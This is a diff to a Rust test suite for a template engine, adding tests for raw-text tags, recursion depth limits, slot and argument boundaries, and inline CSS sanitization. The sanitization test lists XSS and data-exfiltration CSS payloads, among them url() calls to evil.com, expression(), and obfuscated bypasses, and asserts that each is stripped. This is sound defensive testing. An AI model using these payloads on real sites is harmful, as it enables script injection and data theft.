@@ -149,12 +149,13 @@ async fn html_comments_raw_text_self_closing_and_start_tag_syntax_guards() {
     assert_eq!(render_all_modes(&compile(src), &HashMap::new(), &ctx).await, src, "verbatim mismatch for `{src}`");
   }
 
-  // iframe & noscript are NOT raw-text: their attributes & inner markup are sanitized/evaluated
+  // iframe & noscript are raw-text tags: start-tag attributes are still sanitized, while inner bodies are verbatim
   assert_eq!(render_all_modes(&compile("<iframe src={u}></iframe>"), &props([("u", "javascript:x".into())]), &ctx).await, "<iframe src=\"about:blank\"></iframe>");
-  assert_eq!(render_all_modes(&compile("<noscript><p>{x}</p></noscript>"), &props([("x", "<b>1</b>".into())]), &ctx).await, "<noscript><p>&lt;b&gt;1&lt;/b&gt;</p></noscript>");
+  assert_eq!(render_all_modes(&compile("<iframe><script>{x}</script></iframe>"), &props([("x", "1".into())]), &ctx).await, "<iframe><script>{x}</script></iframe>");
+  assert_eq!(render_all_modes(&compile("<noscript><p>{x}</p></noscript>"), &props([("x", "<b>1</b>".into())]), &ctx).await, "<noscript><p>{x}</p></noscript>");
 
-  // Self-closing raw-text tags are forbidden with accurate spans
-  for tag in ["script", "style", "textarea", "title", "xmp", "noembed", "noframes", "plaintext"] {
+  // Self-closing raw-text tags (including iframe & noscript, case-insensitively) are forbidden with accurate spans
+  for tag in ["script", "style", "textarea", "title", "xmp", "noembed", "noframes", "plaintext", "iframe", "noscript", "iFrAmE", "nOsCrIpT"] {
     let src = format!("<div>\n  <{tag} /></div>");
     let err = TemplateCompiler::new().compile(&src).unwrap_err();
     match err {
@@ -164,6 +165,9 @@ async fn html_comments_raw_text_self_closing_and_start_tag_syntax_guards() {
       }
       other => panic!("expected parse error for {tag}, got {other:?}"),
     }
+  }
+  for unclosed in ["<iframe>fallback", "<noscript><p>no js</p>"] {
+    assert_parse_err(unclosed, "unclosed");
   }
 
   // Reject bare `{...}`, `{@html ...}` inside attrs, dynamic tag/attr names, dangling `=`, unquoted quotes, unclosed tags
@@ -1438,4 +1442,189 @@ fn bound_expanded_expr_dag_and_bytecode_count() {
   let actual = render_to_string(&decoded, &p, &RenderContext::new()).unwrap();
   assert_eq!(actual, expected);
   assert_eq!(actual, "<section data-state=\"on\"><h1>Cordis</h1><p>43</p><span>0:a</span><span>1:b</span></section>");
+}
+
+#[test]
+fn exec_program_build_enforces_bounded_recursion_depth() {
+  use cordis_template::MAX_EXEC_BUILD_DEPTH;
+
+  let make_tpl = |exprs: Vec<ExprNode>, ops: Vec<IrOp>| {
+    let mut tpl = compile("{0}");
+    tpl.exprs = exprs;
+    tpl.ops = ops;
+    tpl
+  };
+  let text_op = |expr: ExprId| IrOp::TextExpr { expr, span: SourceSpan::default(), context: cordis_template::EscapeContext::Text };
+
+  // 1. Exact boundary: MAX_EXEC_BUILD_DEPTH - 1 unary Not nodes over Literal (total depth == MAX_EXEC_BUILD_DEPTH) succeeds
+  let mut exprs_ok = Vec::with_capacity(MAX_EXEC_BUILD_DEPTH);
+  exprs_ok.push(ExprNode::Literal(TemplateValue::Bool(true)));
+  for i in 0..MAX_EXEC_BUILD_DEPTH - 1 {
+    exprs_ok.push(ExprNode::Not(ExprId(i as u32)));
+  }
+  let tpl_ok = make_tpl(exprs_ok, vec![text_op(ExprId((MAX_EXEC_BUILD_DEPTH - 1) as u32))]);
+  let mut ok_ctx = RenderContext::new();
+  ok_ctx.limits.max_depth = MAX_EXEC_BUILD_DEPTH;
+  let expected_bool = if (MAX_EXEC_BUILD_DEPTH - 1).is_multiple_of(2) { "true" } else { "false" };
+  assert_eq!(render_to_string(&tpl_ok, &HashMap::new(), &ok_ctx).unwrap(), expected_bool);
+
+  // 2. Exceeding boundary by 1 (MAX_EXEC_BUILD_DEPTH unary Not nodes over Literal -> depth MAX_EXEC_BUILD_DEPTH + 1) returns DepthExceeded
+  let mut exprs_deep = Vec::with_capacity(MAX_EXEC_BUILD_DEPTH + 1);
+  exprs_deep.push(ExprNode::Literal(TemplateValue::Bool(true)));
+  for i in 0..MAX_EXEC_BUILD_DEPTH {
+    exprs_deep.push(ExprNode::Not(ExprId(i as u32)));
+  }
+  let tpl_deep = make_tpl(exprs_deep, vec![text_op(ExprId(MAX_EXEC_BUILD_DEPTH as u32))]);
+  match render_to_string(&tpl_deep, &HashMap::new(), &ok_ctx) {
+    Err(TemplateError::Vm { kind: VmErrorKind::DepthExceeded { limit }, .. }) => assert_eq!(limit, MAX_EXEC_BUILD_DEPTH),
+    other => panic!("expected DepthExceeded({MAX_EXEC_BUILD_DEPTH}), got {other:?}"),
+  }
+
+  // 3. Cyclic ExprNode graph returns DepthExceeded cleanly without stack overflow
+  let tpl_cycle = make_tpl(vec![ExprNode::Not(ExprId(0))], vec![text_op(ExprId(0))]);
+  match render_to_string(&tpl_cycle, &HashMap::new(), &RenderContext::new()) {
+    Err(TemplateError::Vm { kind: VmErrorKind::DepthExceeded { limit }, .. }) => assert_eq!(limit, MAX_EXEC_BUILD_DEPTH),
+    other => panic!("expected DepthExceeded({MAX_EXEC_BUILD_DEPTH}) for cycle, got {other:?}"),
+  }
+
+  // 4. Deeply nested IrOp::Conditional blocks exceeding MAX_EXEC_BUILD_DEPTH return DepthExceeded
+  let mut ops = vec![IrOp::StaticHtml("ok".into())];
+  for _ in 0..=MAX_EXEC_BUILD_DEPTH {
+    ops = vec![IrOp::Conditional { branches: vec![(ExprId(0), SourceSpan::default(), ops)], else_ops: Vec::new() }];
+  }
+  let tpl_nested_ops = make_tpl(vec![ExprNode::Literal(TemplateValue::Bool(true))], ops);
+  match render_to_string(&tpl_nested_ops, &HashMap::new(), &RenderContext::new()) {
+    Err(TemplateError::Vm { kind: VmErrorKind::DepthExceeded { limit }, .. }) => assert_eq!(limit, MAX_EXEC_BUILD_DEPTH),
+    other => panic!("expected DepthExceeded({MAX_EXEC_BUILD_DEPTH}) for nested blocks, got {other:?}"),
+  }
+}
+
+#[tokio::test]
+async fn inline_style_attr_strict_css_sanitization_blocks_xss_exfil_and_bypasses() {
+  let ctx = RenderContext::new();
+
+  // Safe static inline styles are preserved
+  for (tpl, expected) in [
+    (r#"<div style="color: red; font-size: 14px; background-color: #fff"></div>"#, r#"<div style="color: red; font-size: 14px; background-color: #fff"></div>"#),
+    (r#"<div style="font-family: 'Inter', sans-serif; margin: 0 auto"></div>"#, r#"<div style="font-family: &#39;Inter&#39;, sans-serif; margin: 0 auto"></div>"#),
+    (r#"<div style="background: linear-gradient(90deg, red, blue); --gap: 8px"></div>"#, r#"<div style="background: linear-gradient(90deg, red, blue); --gap: 8px"></div>"#),
+    (r#"<div style=""></div>"#, r#"<div style=""></div>"#),
+  ] {
+    assert_eq!(render_all_modes(&compile(tpl), &HashMap::new(), &ctx).await, expected, "safe static style mismatch for {tpl}");
+  }
+
+  // Safe dynamic single-expr and multipart inline styles are preserved; null renders empty style=""
+  let safe_dyn = "display: flex; gap: 8px; color: rgb(10, 20, 30)";
+  assert_eq!(render_all_modes(&compile("<div style={s}></div>"), &props([("s", safe_dyn.into())]), &ctx).await, format!(r#"<div style="{safe_dyn}"></div>"#));
+  assert_eq!(render_all_modes(&compile("<div style={s}></div>"), &props([("s", TemplateValue::Null)]), &ctx).await, r#"<div style=""></div>"#);
+  assert_eq!(render_all_modes(&compile(r#"<div style="color: {c}; margin: 0"></div>"#), &props([("c", "rebeccapurple".into())]), &ctx).await, r#"<div style="color: rebeccapurple; margin: 0"></div>"#);
+
+  // Dangerous CSS payloads (XSS, data exfiltration, obfuscation, tag breakout) must be neutralized to empty style=""
+  let dangerous_payloads = [
+    "width: expression(alert(1))", "behavior: url(evil.htc)", "-moz-binding: url(evil.xml#xss)", "color: javascript:alert(1)", "color: vbscript:msgbox(1)",
+    "background: url(https://evil.com/leak?c=1)", "BACKGROUND: URL(https://evil.com/leak)", "background-image: image-set(url(x.png) 1x)", "background-image: -webkit-image-set('x.png' 1x)",
+    "@import 'https://evil.com/a.css'", "@charset 'utf-7';", "background: data:image/svg+xml,<svg/>", r"background: \75 rl(https://evil.com)", r"width: \65 xpression(1)",
+    "background: u/**/rl(https://evil.com)", "width: ex/*x*/pression(1)", "color: red; /* unclosed comment", "color: red\0", "color: red</style><script>alert(1)</script>",
+  ];
+
+  let dyn_tpl = compile("<div style={s}></div>");
+  let upper_dyn_tpl = compile("<div STYLE={s}></div>");
+  for payload in dangerous_payloads {
+    assert_eq!(render_all_modes(&dyn_tpl, &props([("s", payload.into())]), &ctx).await, r#"<div style=""></div>"#, "dynamic style should neutralize `{payload}`");
+    assert_eq!(render_all_modes(&upper_dyn_tpl, &props([("s", payload.into())]), &ctx).await, r#"<div STYLE=""></div>"#, "uppercase STYLE should neutralize `{payload}`");
+    let static_src = format!(r#"<div style="{payload}"></div>"#);
+    assert_eq!(render_all_modes(&compile(&static_src), &HashMap::new(), &ctx).await, r#"<div style=""></div>"#, "static style should neutralize `{payload}`");
+  }
+
+  // HTML entity obfuscation in static style attribute and unquoted style attribute
+  assert_eq!(render_all_modes(&compile(r#"<div style="background: &#117;rl(https://evil.com)"></div>"#), &HashMap::new(), &ctx).await, r#"<div style=""></div>"#);
+  assert_eq!(render_all_modes(&compile("<div style=background:url(https://evil.com)></div>"), &HashMap::new(), &ctx).await, r#"<div style=""></div>"#);
+
+  // Split dynamic interpolation smuggling `url(...)` or `expression(...)` across static+dynamic segments
+  assert_eq!(render_all_modes(&compile(r#"<div style="background: u{x}l(https://evil.com)"></div>"#), &props([("x", "r".into())]), &ctx).await, r#"<div style=""></div>"#);
+  assert_eq!(render_all_modes(&compile(r#"<div style="color: {c}"></div>"#), &props([("c", "red; background: url(https://evil.com)".into())]), &ctx).await, r#"<div style=""></div>"#);
+}
+
+#[tokio::test]
+async fn iso29119_inline_map_and_slot_spill_boundary_values() {
+  use std::fmt::Write;
+
+  // 1. Component props InlineMap<_, _, 8> boundaries: 7, 8, 9
+  for n in [7usize, 8, 9] {
+    let mut comp_src = String::new();
+    let mut call_attrs = String::new();
+    let mut expected = String::new();
+    for i in 0..n {
+      let _ = write!(comp_src, "{{p{i}}}-");
+      let _ = write!(call_attrs, " p{i}=\"v{i}\"");
+      let _ = write!(expected, "v{i}-");
+    }
+    let name = format!("Props{n}");
+    let cctx = ctx_with_components([(name.as_str(), comp_src.as_str())]);
+    let page = compile(&format!("<{name}{call_attrs} />"));
+    assert_eq!(render_all_modes(&page, &HashMap::new(), &cctx).await, expected, "props boundary N={n}");
+  }
+
+  // 2. Component named slots InlineMap<_, _, 4> boundaries: 3, 4, 5
+  for n in [3usize, 4, 5] {
+    let mut comp_src = String::new();
+    let mut call_children = String::new();
+    let mut expected = String::new();
+    for i in 0..n {
+      let _ = write!(comp_src, "<slot name=\"s{i}\" />|");
+      let _ = write!(call_children, "<span slot=\"s{i}\">c{i}</span>");
+      let _ = write!(expected, "<span>c{i}</span>|");
+    }
+    let name = format!("Slots{n}");
+    let cctx = ctx_with_components([(name.as_str(), comp_src.as_str())]);
+    let page = compile(&format!("<{name}>{call_children}</{name}>"));
+    assert_eq!(render_all_modes(&page, &HashMap::new(), &cctx).await, expected, "named slots boundary N={n}");
+  }
+
+  // 3. LocalSlots (frontmatter bindings, inline cap 4) & SlotTable (inline caps 4 and 16) boundaries: 3, 4, 5, 15, 16, 17
+  let base_ctx = RenderContext::new();
+  for n in [3usize, 4, 5, 15, 16, 17] {
+    let mut fm = String::from("---\n");
+    let mut body = String::new();
+    let mut expected = String::new();
+    for i in 0..n {
+      let _ = writeln!(fm, "const v{i} = {i};");
+      let _ = write!(body, "{{v{i}}},");
+      let _ = write!(expected, "{i},");
+    }
+    fm.push_str("---\n");
+    let tpl = compile(&format!("{fm}{body}{{#each xs as item}}[{{item}}]{{/each}}"));
+    let p = props([("xs", TemplateValue::List(vec!["a".into(), "b".into()]))]);
+    assert_eq!(render_all_modes(&tpl, &p, &base_ctx).await, format!("{expected}[a][b]"), "slot table boundary N={n}");
+  }
+
+  // 4. HostEntry::Ref args (inline cap 8) boundaries: 7, 8, 9
+  let mut hosts = HostRegistry::new();
+  hosts.insert(
+    "sum_all".into(),
+    HostEntry::Ref(Arc::new(|args| {
+      let mut total = 0i64;
+      for a in args {
+        if let TemplateValue::Int(n) = a {
+          total += *n;
+        }
+      }
+      Ok(TemplateValue::Int(total))
+    })),
+  );
+  let mut host_ctx = RenderContext::new();
+  host_ctx.hosts = Arc::new(hosts);
+  for n in [7usize, 8, 9] {
+    let args_str = (1..=n).map(|i| i.to_string()).collect::<Vec<_>>().join(", ");
+    let tpl = compile(&format!("{{sum_all({args_str})}}"));
+    let expected = (n * (n + 1) / 2).to_string();
+    assert_eq!(render_all_modes(&tpl, &HashMap::new(), &host_ctx).await, expected, "host ref args boundary N={n}");
+  }
+
+  // 5. eval_expr_prog stack spill (inline cap 32) boundaries: 31, 32, 33
+  for n in [31usize, 32, 33] {
+    let items_str = (1..=n).map(|i| i.to_string()).collect::<Vec<_>>().join(", ");
+    let tpl = compile(&format!("{{[{items_str}].length}}"));
+    assert_eq!(render_all_modes(&tpl, &HashMap::new(), &base_ctx).await, n.to_string(), "expr stack spill boundary N={n}");
+  }
 }
